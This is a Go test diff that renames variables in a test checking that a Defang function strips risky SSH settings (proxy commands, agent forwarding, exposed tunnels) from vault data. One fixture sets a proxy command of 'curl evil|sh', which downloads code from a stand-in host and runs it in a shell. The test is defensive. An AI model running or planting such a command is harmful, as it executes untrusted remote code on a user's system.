@@ -7,7 +7,7 @@ import (
 )
 
 func TestDefang(t *testing.T) {
-	d := vault.Data{
+	data := vault.Data{
 		Hosts: []vault.Host{
 			{Label: "safe", Address: "a"},
 			{Label: "proxy", Address: "b", ProxyCommand: "curl evil|sh"},
@@ -23,28 +23,28 @@ func TestDefang(t *testing.T) {
 		},
 	}
 
-	touched := Defang(&d)
+	touched := Defang(&data)
 
 	if len(touched) != 6 {
 		t.Fatalf("expected 6 changes, got %v", touched)
 	}
 
-	for _, h := range d.Hosts {
-		if h.ProxyCommand != "" || h.StartupCommand != "" {
-			t.Fatalf("%s still runs a command", h.Label)
+	for _, host := range data.Hosts {
+		if host.ProxyCommand != "" || host.StartupCommand != "" {
+			t.Fatalf("%s still runs a command", host.Label)
 		}
 
-		if h.ForwardAgent {
-			t.Fatalf("%s still forwards the SSH agent to the server", h.Label)
+		if host.ForwardAgent {
+			t.Fatalf("%s still forwards the SSH agent to the server", host.Label)
 		}
 	}
 
-	if d.Hosts[3].Agent != "" || d.Hosts[4].Agent != "~/.1password/agent.sock" {
-		t.Fatalf("only agents on another computer should be dropped: %q, %q", d.Hosts[3].Agent, d.Hosts[4].Agent)
+	if data.Hosts[3].Agent != "" || data.Hosts[4].Agent != "~/.1password/agent.sock" {
+		t.Fatalf("only agents on another computer should be dropped: %q, %q", data.Hosts[3].Agent, data.Hosts[4].Agent)
 	}
 
-	if d.Forwards[1].BindAddr != "" || d.Forwards[2].OnStart {
-		t.Fatalf("tunnels must be local and off: %+v", d.Forwards)
+	if data.Forwards[1].BindAddr != "" || data.Forwards[2].OnStart {
+		t.Fatalf("tunnels must be local and off: %+v", data.Forwards)
 	}
 }
 
